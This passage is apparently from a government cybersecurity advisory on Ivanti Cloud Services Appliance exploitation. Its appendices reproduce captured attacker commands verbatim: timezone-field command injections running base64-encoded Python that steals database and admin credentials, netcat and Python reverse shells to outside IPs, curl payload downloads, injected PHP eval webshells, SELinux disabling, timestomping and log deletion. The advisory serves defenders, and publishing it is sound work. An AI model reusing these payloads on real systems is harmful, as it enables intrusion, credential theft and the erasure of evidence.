+<td>{<br/>Sep  5 22:22:06 REDACTED gsb[9367]: /etc/php.ini<br/>rewritten with new timezone: ';export PGPASSWORD=`cat /opt/landesk/broker/broker.conf | grep PGSQL_PW | cut -d '=' -f2-`;echo <br/>"update user_info set organization='||/usr/bin/echo import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>  if t and m:<br/>      msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>  else:<br/>      msg = ''<br/>  os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>  r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>  r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>  dbpwd = re.findall("PGSQL_PW=(.*)", f.read<br/>())[0]<br/>if r:<br/>  p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>  os.system("tar zxvf {}".format(r))<br/>  while True:<br/>      for f in os.listdir('.'):<br/>          if re.match("php\w{6}", f):<br/>              os.chmod(f, 0o777)<br/>              m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>              if m:<br/>                  set_msg(dbpwd, "PASSWORD", m)<br/>                  time.sleep(30)<br/>                  set_msg(dbpwd)<br/>                  exit()<br/>else:<br/>  set_msg(dbpwd, 'ERROR', 'NO BACKUP')<br/>| /usr/bin/base64 -d | python||' where username='admin'"|psql -d brokerdb -U gsbadmin;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  6 02:39:11 REDACTED gsb[21266]: /etc/php.ini<br/>rewritten with new timezone: ';/usr/bin/echo <br/>import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>  if t and m:<br/>      msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>  else:<br/>      msg = ''<br/>  os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>  r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>  r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>  dbpwd = re.findall("PGSQL_PW=(.*)", f.read<br/>())[0]<br/>if r:<br/>  p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>  os.system("tar zxvf {}".format(r))<br/>  while True:<br/>      for f in os.listdir('.'):<br/>          if re.match("php\w{6}", f):<br/>              os.chmod(f, 0o777)<br/>              m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>              if m:<br/>                  set_msg(dbpwd, "PASSWORD", m)<br/>                  time.sleep(30)<br/>                  set_msg(dbpwd)<br/>                  exit()<br/>else:<br/>  set_msg(dbpwd, 'ERROR', 'NO BACKUP')  <br/>| /usr/bin/base64 -d | python;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  6 03:03:44 REDACTED gsb[11427]: /etc/php.ini<br/>rewritten with new timezone: ';bash /tmp/Xa27efd2.tmp;' (1)<br/>}</td>
+</tr>
+<tr>
+<td>{<br/>Sep  8 05:18:35 REDACTED gsb[5132]: /etc/php.ini<br/>rewritten with new timezone: ';/sbin/backuptool --backup;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  8 05:19:34 REDACTED gsb[5325]: /etc/php.ini<br/>rewritten with new timezone: ';/usr/bin/echo <br/>import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>  if t and m:<br/>      msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>  else:<br/>      msg = ''<br/>  os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>  r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>  r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>  dbpwd = re.findall("PGSQL_PW=(.*)", f.read<br/>())[0]<br/>if r:<br/>  p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>  os.system("tar zxvf {}".format(r))<br/>  while True:<br/>      for f in os.listdir('.'):<br/>          if re.match("php\w{6}", f):<br/>              os.chmod(f, 0o777)<br/>              m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>              if m:<br/>                  set_msg(dbpwd, "PASSWORD", m)<br/>                  time.sleep(30)<br/>                  set_msg(dbpwd)<br/>                  exit()<br/>else:<br/>  set_msg(dbpwd, 'ERROR', 'NO BACKUP')   <br/>| /usr/bin/base64 -d | python;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  8 10:37:35 REDACTED gsb[6196]: /etc/php.ini<br/>rewritten with new timezone: ';nc REDACTED<br/>80 -ssl -e /bin/bash;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  8 10:40:38 REDACTED gsb[8758]: /etc/php.ini<br/>rewritten with new timezone: ';curl https://gggg.oyr2ohrm.eyes.sh<br/>/;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  8 10:41:35 REDACTED gsb[7475]: /etc/php.ini<br/>rewritten with new timezone: ';curl 98.98.54.209/a.sh -o /dev/shm/a.sh<br/>;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  8 13:10:37 REDACTED gsb[22555]: /etc/php.ini<br/>rewritten with new timezone: ';nc REDACTED<br/>80 --ssl -e /bin/bash;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  8 13:21:06 REDACTED gsb[24954]: /etc/php.ini<br/>rewritten with new timezone: ';nc REDACTED<br/>80 --ssl -e /bin/bash;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep  8 20:23:14 REDACTED gsb[1899]: /etc/php.ini<br/>rewritten with new timezone: ';export PGPASSWORD=`cat /opt/landesk/broker/broker.conf | grep PGSQL_PW | cut -d '=' -f2-`;echo <br/>"update user_info set organization='||/usr/bin/echo import os, re, base64, time<br/>os.chdir("/tmp")<br/>d = "/backups"<br/>def set_msg(p, t='', m=''):<br/>  if t and m:<br/>      msg = 'AA{}:{}BB'.format(t, base64.b64encode(m.encode()).decode())<br/>  else:<br/>      msg = ''<br/>  os.system('''export PGPASSWORD={};echo "update user_info set organization='{}' where username='admin'"|psql -d brokerdb -U gsbadmin'''.format(p, msg))<br/>try:<br/>  r = max([os.path.join(d, f) for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))], key=os.path.getmtime)<br/>except:<br/>  r = None<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>  dbpwd = re.findall("PGSQL_PW=(.*)", f.read<br/>())[0]<br/>if r:<br/>  p = os.popen("export PGPASSWORD={};echo SELECT passwd FROM user_info WHERE username=\\'admin\\' | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().split("\n")[-4].strip().split(':')<br/>  os.system("tar zxvf {}".format(r))<br/>  while True:<br/>      for f in os.listdir('.'):<br/>          if re.match("php\w{6}", f):<br/>              os.chmod(f, 0o777)<br/>              m = os.popen("./{} {} {} {} root/.certs/{}.key {}".format(f, p[4], p[5], p[6], p[1], p[1])).read().strip()<br/>              if m:<br/>                  set_msg(dbpwd, "PASSWORD", m)<br/>                  time.sleep(30)<br/>                  set_msg(dbpwd)<br/>                  exit()<br/>else:<br/>  set_msg(dbpwd, 'ERROR', 'NO BACKUP')   <br/>| /usr/bin/base64 -d | python||' where username='admin'"|psql -d brokerdb -U gsbadmin;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep 10 04:36:30 REDACTED gsb[16012]: /etc/php.ini<br/>rewritten with new timezone: ';/usr/bin/echo <br/>python -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("45.33.101.53<br/>",443));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'== | /usr/bin/base64 -d | /bin/bash;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep 10 11:48:32 csa gsb[6829]: /etc/php.ini<br/>rewritten with new timezone: ';/bin/<br/>python -c 'import<br/>socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("156.234.193.18",44345));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/bash","-i"]);';' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<table>
+<tbody>
+<tr>
+<td>{<br/>Sep 10 05:33:42 REDACTED gsb[17292]: /etc/php.ini<br/>rewritten with new timezone: ';/usr/bin/echo <br/>import os, re, time<br/>os.chdir("/tmp")<br/>d = "/backups/backup-09-01-2024_010101.tar.gz"<br/>with open("/opt/landesk/broker/broker.conf") as f:<br/>  dbpwd = re.findall("PGSQL_PW=(.*)", f.read<br/>())[0]<br/>if os.path.exists(d):<br/>  os.system("tar zxf {}".format(d))<br/>  pwd = os.popen("export PGPASSWORD={};echo SELECT username,passwd FROM user_info | psql -d brokerdb -U gsbadmin -h localhost".format(dbpwd)).read().strip()<br/>  p = pwd.split(':')<br/>  k = os.popen("cat root/.certs/{}.0".format(p[1])).read().strip()<br/>  os.system('''export PGPASSWORD={};echo "INSERT INTO blockedcerts (blockedcerts_idn, core, hash, description, created) VALUES (1, '{}', '1', '{}', '2024-03-13 05:10:16.926012')"|psql -d brokerdb -U gsbadmin'''.format(dbpwd, k[0:200], k[200:700]))<br/>  os.system('''export PGPASSWORD={};echo "INSERT INTO blockedcerts (blockedcerts_idn, core, hash, description, created) VALUES (2, '{}', '2', '{}', '2024-03-13 05:10:16.926012')"|psql -d brokerdb -U gsbadmin'''.format(dbpwd, k[700:900], k[900:]))<br/>  os.system('''export PGPASSWORD={};echo "INSERT INTO blockedcerts (blockedcerts_idn, core, hash, description, created) VALUES (3, '{}', '3', '{}', '2024-03-13 05:10:16.926012')"|psql -d brokerdb -U gsbadmin'''.format(dbpwd, pwd[0:200], pwd[200:700]))<br/>  time.sleep(60)<br/>  os.system('''export PGPASSWORD={};echo "DELETE FROM blockedcerts"|psql -d brokerdb -U gsbadmin'''.format(dbpwd))<br/>  os.system("rm -rdf *;rm -rf *")== | /usr/bin/base64 -d | python;' (1)<br/>}</td>
+</tr>
+</tbody>
+</table>
+<h2><strong>Appendix B: Sudo Commands</strong></h2>
+<p>See <strong>Table 14</strong> for a list of known sudo commands executed by the threat actors.</p>
+<table>
+<thead>
+<tr>
+<th>Command</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>sudo:  nobody : user NOT in sudoers ; TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/opt/landesk/ldms/LDClient/ldpclient -i ;export PGPASSWORD=`cat /opt/landesk/broker/broker.conf | grep PGSQL_PW | cut -d '=' -f2-`;echo "update user_info set organization='||/usr/bin/echo aW1wb3J0IG9zLCByZSwgYmFzZTY0LCB0aW1lCm9zLmNoZGlyKCIvdG1wIikKZCA9ICIvYmFja3VwcyIKZGVmIHNldF9tc2cocCwgdD0nJywgbT0nJyk6CiAgICBpZiB0IGFuZCBtOgogICAgICAgIG1zZyA9ICdBQXt9Ont9QkInLmZvcm1hdCh0LCBiYXNlNjQuYjY0ZW5jb2RlKG0uZW5jb2RlKCkpLmRlY29kZSgpKQogICAgZWxzZToKICAgICAgICBtc2cgPSAnJwogICAgb3Muc3lzdGVtKCcnJ2V4cG9ydCBQR1BBU1NXT1JEPXt9O2VjaG8gInVwZGF0ZSB1c2VyX2luZm8gc2V0IG9yZ2FuaXphdGlvbj0ne30nIHdoZXJlIHVzZXJuYW1lPSdhZG1pbicifHBzcWwgLWQgYnJva2VyZGIgLVUgZ3NiYWRtaW4nJycuZm9ybWF0KHAsIG1zZykpCnRyeToKICAgIHIgPSBtYXgoW29zLnBhdGguam9pbihkLCBmKSBmb3IgZiBpbiBvcy5saXN0ZGlyKGQpIGlmIG9zLnBhdGguaXNmaWxlKG9zLnBhdGguam9pbihkLCBmKSldLCBrZXk9b3MucGF0aC5nZXRtdGltZSkKZXhjZXB0OgogICAgciA9IE5vbmUKd2l0aCBvcGVuKCIvb3B0L2xhbmRlc2svYnJva2VyL2Jyb2tlci5jb25mIikgYXMgZjoKICAgIGRicHdkID0gcmUuZmluZGFsbCgiUEdTUUxfUFc9KC4qKSIsIGYucmVhZCgpKVswXQppZiByOgogICAgcCA9IG9zLnBvcGVuKCJleHBvcnQgUEdQQVNTV09SRD17fTtlY2hvIFNFTEVDVCBwYXNzd2QgRlJPTSB1c2VyX2luZm8gV0hFUkUgdXNlcm5hbWU9XFwnYWRtaW5cXCcgfCBwc3FsIC1kIGJyb2tlcmRiIC1VIGdzYmFkbWluIC1oIGxvY2FsaG9zdCIuZm9ybWF0KGRicHdkKSkucmVhZCgpLnNwbGl0KCJcbiIpWy00XS5zdHJpcCgpLnNwbGl0KCc6JykKICAgIG9zLnN5c3RlbSgidGFyIHp4dmYge30iLmZvcm1hdChyKSkKICAgIHdoaWxlIFRydWU6CiAgICAgICAgZm9yIGYgaW4gb3MubGlzdGRpcignLicpOgogICAgICAgICAgICBpZiByZS5tYXRjaCgicGhwXHd7Nn0iLCBmKToKICAgICAgICAgICAgICAgIG9zLmNobW9kKGYsIDBvNzc3KQogICAgICAgICAgICAgICAgbSA9IG9zLnBvcGVuKCIuL3t9IHt9IHt9IHt9IHJvb3QvLmNlcnRzL3t9LmtleSB7fSIuZm9ybWF0KGYsIHBbNF0sIHBbNV0sIHBbNl0sIHBbMV0sIHBbMV0pKS5yZWFkKCkuc3RyaXAoKQogICAgICAgICAgICAgICAgaWYgbToKICAgICAgICAgICAgICAgICAgICBzZXRfbXNnKGRicHdkLCAiUEFTU1dPUkQiLCBtKQogICAgICAgICAgICAgICAgICAgIHRpbWUuc2xlZXAoMjQwKQogICAgICAgICAgICAgICAgICAgIHNldF9tc2coZGJwd2QpCiAgICAgICAgICAgICAgICAgICAgZXhpdCgpCmVsc2U6CiAgICBzZXRfbXNnKGRicHdkLCAnRVJST1InLCAnTk8gQkFDS1VQJykKICAgIAogICAgCg== | /usr/bin/base64 -d | python||' where username='admin'"|psql -d brokerdb -U gsbadmin;</td>
+<td>
+<p>Updates the “organization” field of the “admin” account in the PGSQL database with python script decoded from base64. </p>
+<p>The python script decompresses the latest backup of the PGSQL database and extracts the password for the gsbadmin account to access the database.</p>
+</td>
+</tr>
+<tr>
+<td>nobody : user NOT in sudoers ; TTY=unknown ; PWD=/usr/bin ; USER=root ; COMMAND=/sbin/setenforce 0</td>
+<td>Temporarily disables SELinux.</td>
+</tr>
+<tr>
+<td>sudo: admin : TTY=unknown ; PWD=/tmp ; USER=root ; COMMAND=/bin/sh -c echo REDACTED_BASE64_PASSWORD | base64 &gt;/opt/landesk/broker/webroot/gsb/site.cnf</td>
+<td>Exfiltrates credentials and places them in a site.cnf webfile.</td>
+</tr>
+<tr>
+<td>sudo: admin : TTY=unknown ; PWD=/tmp ; USER=root ; COMMAND=/bin/sh -c echo PD9waHAgZXZhbCgkX1BPU1RbImNiNzg2OGM0NjA zNTQ4NTdiNzE5MjA0ZTI3NjZlZGJlIl0pOw== | base64 -d &gt;/opt/landesk/broker/webroot/gsb/view.php</td>
+<td>Creates a webshell at view.php.</td>
+</tr>
+<tr>
+<td>
+<p>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/subin/tripwire --update ;/usr/bin/echo ZWNobyAiPD9waHAgc3lzdGVtKCcvYmluL3N1ZG8gJy4Gq</p>
+<p>FwkX1JFUVVFU1RbJ2EnXSk7IiA+IC9vcHQvbGFuZGVzay9icm</p>
+<p>9rZXIvd2Vicm9vdC9nc2IvaGVscC5waHA= | /usr/bin/base64 -d | /bin/bash;</p>
+</td>
+<td>Creates a webshell at help.php.</td>
+</tr>
+<tr>
+<td>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;sed -i 's/setPhpTimeZone($TIMEZONE)/\/\/ setPhpTimeZone()/g' /opt/landesk/broker/webroot/gsb/DateTimeTab.php</td>
+<td>Comments out the function setPhpTimeZone in DateTimeTab.php that logs the full exploit command.</td>
+</tr>
+<tr>
+<td>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;sed -i 's/setSystemTimeZone( $TIMEZONE )/\/\/ setSystemTimeZone( $TIMEZONE )/g' /opt/landesk/broker/webroot/gsb/DateTimeTab.php</td>
+<td>Comments out the vulnerable function setSystemTimeZone in DateTimeTab.php.</td>
+</tr>
+<tr>
+<td>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;sed -i 's/GSB main page/GSB main page\neval($_POST["in39112cnnpkyc1os01q34gp6r60akgi"])\;/g' /opt/landesk/broker/webroot/client/index.php</td>
+<td>Adds a webshell into index.php.</td>
+</tr>
+<tr>
+<td>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;sed -i 's/$canvas_height = 600;/$canvas_height = 600;\n\teval($_POST["in39112cnnpkyc1os01q34gp6r60akgi"]);/' /opt/landesk/broker/webroot/gsb/style.php</td>
+<td>Adds a webshell into style.php.</td>
+</tr>
+<tr>
+<td>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;touch -r /opt/landesk/broker/webroot/client/about.php /opt/landesk/broker/webroot/client/index.php</td>
+<td>Timestomping attempt to change the access and modification of time of index.php.</td>
+</tr>
+<tr>
+<td>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;touch -r /opt/landesk/broker/webroot/client/about.php /opt/landesk/broker/webroot/gsb/style.php</td>
+<td>Timestomping attempt to change the access and modification time of style.php</td>
+</tr>
+<tr>
+<td>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;touch -r /opt/landesk/broker/webroot/client/about.php /opt/landesk/broker/webroot/gsb/DateTimeTab.php</td>
+<td>Timestomping attempt to change the access and modification time of DateTimeTab.php.</td>
+</tr>
+<tr>
+<td>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;rm /opt/landesk/broker/webroot/gsb/help.php</td>
+<td>Timestomping attempt to change the access and modification time of help.php</td>
+</tr>
+<tr>
+<td>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;rm /var/log/messages</td>
+<td>Removes evidence.</td>
+</tr>
+<tr>
+<td>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;rm /opt/landesk/broker/webroot/gsb/site.cnf</td>
+<td>Removes site.cnf file (exfiltrated credentials).</td>
+</tr>
+<tr>
+<td>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;rm /opt/landesk/broker/webroot/client/client.php</td>
+<td>Removes one of the original webshells.</td>
+</tr>
+<tr>
+<td>
+<p>sudo: gsbadmin : TTY=unknown ; PWD=/opt/landesk/broker/webroot/gsb ; USER=root ; COMMAND=/bin/sh -c cd /opt/landesk/broker/webroot/gsb/;rm</p>
+<p>/opt/landesk/broker/webroot/gsb/view.php</p>
+</td>
+<td>Removes one of the original webshells.</td>
+</tr>
+</tbody>
+</table>
+</div>
+</div>
+</div>
+</div>
+</div>
+<div>
+<div>
+<div>
+<div><p>This product is provided subject to this <a href="/notification">Notification</a> and this <a href="/privacy-policy">Privacy &amp; Use</a> policy.</p></div></div>
+</div>
+</div>
+</div>
+<div>
+<div>
+<div>
+<div>
+<h3>Tags</h3>
+<div>
+<strong>Advisory CVE</strong>:
+                                                                                                                                                                                                                                                                                                                                                <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-8190">CVE-2024-8190</a>,
+                                        <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-8963">CVE-2024-8963</a>,
+                                        <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-9379">CVE-2024-9379</a>,
+                                        <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-9380">CVE-2024-9380</a>
+</div>
+<div>
+<strong>Audience</strong>:
+                                                                                                                                                                                                                                                                                                                                                <a href="/audiences/industry">Industry</a>,
+                                        <a href="/audiences/small-and-medium-businesses">Small and Medium Businesses</a>
+</div>
+<div>
+<strong>Sector</strong>:
+                                                                                                                                                                                                                                                                                                                                                <a href="/topics/critical-infrastructure-security-and-resilience/critical-infrastructure-sectors/information-technology-sector">Information Technology Sector</a>
+</div>
+<div>
+<strong>Topics</strong>:
+                                                                                                                                                                                                                                                                                                                                                <a href="/topics/cyber-threats-and-response">Cyber Threats and Response</a>,
+                                        <a href="/topics/cybersecurity-best-practices">Cybersecurity Best Practices</a>,
+                                        <a href="/topics/cyber-threats-and-response/incident-response">Incident Response</a>,
+                                        <a href="/topics/cybersecurity-best-practices/multifactor-authentication">Multifactor Authentication</a>,
+                                        <a href="/topics/cybersecurity-best-practices/organizations-and-cyber-safety">Organizations and Cyber Safety</a>,
+                                        <a href="/topics/cyber-threats-and-advisories/securing-networks">Securing Networks</a>
+</div>
+<div>
+<strong>Co-Sealers and Partners</strong>:
+                                                                                                                                                                                                                                                                                                                                                Federal Bureau of Investigation
+                        </div>
+<div>
+<strong>MITRE ATT&amp;CK TTP</strong>:
+                                                                                                                                                                                                                                                                                                                                                Command and Control (TA0011),
+                                        Credential Access (TA0006),
+                                        Defense Evasion (TA0005),
+                                        Execution (TA0002),
+                                        Exfiltration (TA0010),
+                                        Initial Access (TA0001),
+                                        Lateral Movement (TA0008),
+                                        Persistence (TA0003),
+                                        Privilege Escalation (TA0004),
+                                        Reconnaissance (TA0043)
+                        </div>
+</div>
+</div>
+</div>
+<div>
+<div>
+<div>
+<div>
+<div></div>
+<div>
+<div></div>
+<div>
+<h2>Please share your thoughts</h2>
+<p>We recently updated our anonymous <a href="https://cisasurvey.gov1.qualtrics.com/jfe/form/SV_9n4TtB8uttUPaM6?product=https://www.cisa.gov/news-events/cybersecurity-advisories/aa25-022a">product survey</a>; we welcome your feedback.</p>
+</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+<div>
+<div>
+<div>
+<div>
+<h2><span>Related Advisories</span></h2>
+</div>
+<div>
+<article>
+<div>
+<div>
+<div>
+<div><time>Oct 20, 2026</time>
+</div>
+<div>Cybersecurity Advisory | AA26-293A</div>
+</div>
+<h3>
+<a href="/news-events/cybersecurity-advisories/aa26-293a">
+<span>#StopRansomware: SafePay Ransomware</span>
+</a> </h3>
+</div>
+</div>
+</article>
+<article>
+<div>
+<div>
+<div>
+<div><time>Oct 08, 2026</time>
+</div>
+<div>Cybersecurity Advisory | AA26-281A</div>
+</div>
+<h3>
+<a href="/news-events/cybersecurity-advisories/aa26-281a">
+<span>Chinese Government-linked Cyber Threat Actors Combine Automated and Hands-on Hacking Tools to Steal Sensitive Data </span>
+</a> </h3>
+</div>
+</div>
+</article>
+<article>
+<div>
+<div>
+<div>
+<div><time>Sep 08, 2026</time>
+</div>
+<div>Cybersecurity Advisory | AA26-251A</div>
+</div>
+<h3>
+<a href="/news-events/cybersecurity-advisories/aa26-251a">
+<span>China-Based Artificial Intelligence Companies Conducting Industrial-Scale Distillation Campaigns Against U.S. AI Companies</span>
+</a> </h3>
+</div>
+</div>
+</article>
+<article>
+<div>
+<div>
+<div>
+<div><time>Aug 25, 2026</time>
+</div>
+<div>Cybersecurity Advisory | AA26-237A</div>
+</div>
+<h3>
+<a href="/news-events/cybersecurity-advisories/aa26-237a">
+<span>A Tale of Two SOCs: Insights From Two Red Team Assessments</span>
+</a> </h3>
+</div>
+</div>
+</article>
+</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+</main>
+
+
+<div>
+<div>
+<div>
+<div><!--BEGIN QUALTRICS WEBSITE FEEDBACK SNIPPET--><div><!--DO NOT REMOVE-CONTENTS PLACED HERE--></div><!--END WEBSITE FEEDBACK SNIPPET--></div></div>
+</div>
+</div>
+</div>
+</div>
+
+
+
+
+
+
+
+
+
+
+
+</main>
+</body>
+</html>
